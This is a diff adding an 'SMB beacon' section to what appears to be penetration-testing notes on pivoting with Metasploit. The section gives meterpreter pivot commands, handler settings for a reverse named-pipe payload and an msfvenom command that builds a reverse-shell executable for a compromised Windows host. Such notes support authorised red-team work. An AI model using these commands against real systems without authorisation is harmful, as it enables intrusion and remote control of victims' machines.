@@ -132,3 +132,32 @@ Finally use proxychains to use the socks proxy from that host.
 ```
 proxychains -q xfreerdp /v:ip /u:user /p:pass 
 ```
+
+
+## SMB beacon
+
+Similar to `windows/beacon_smb/bind_pipe` from cobalt strike, if our new compromised machine doesn't have network access to our meterpreter server we can make a pivot from a live meterpreter session.
+
+```
+meterpreter> pivot add -t pipe -l <pipe_host> -n <pipe_name> -a x64 -p windows
+```
+
+Next we need to launch a `exploit/multi/handler`.
+
+```
+set PAYLOAD windows/x64/meterpreter/reverse_named_pipe
+set PIPEHOST <pipe_host>
+set PIPENAME <pipe_name>
+```
+
+And create our loader:
+
+```
+msfvenom -p windows/x64/meterpreter/reverse_named_pipe PIPEHOST=<pivot_host_ip> PIPENAME=<pipe_name> -f exe -o revpipe_x64.exe
+```
+
+After getting the shell to obtain the output we need to load stdapi.
+
+```
+meterpreter> load stdapi
+```
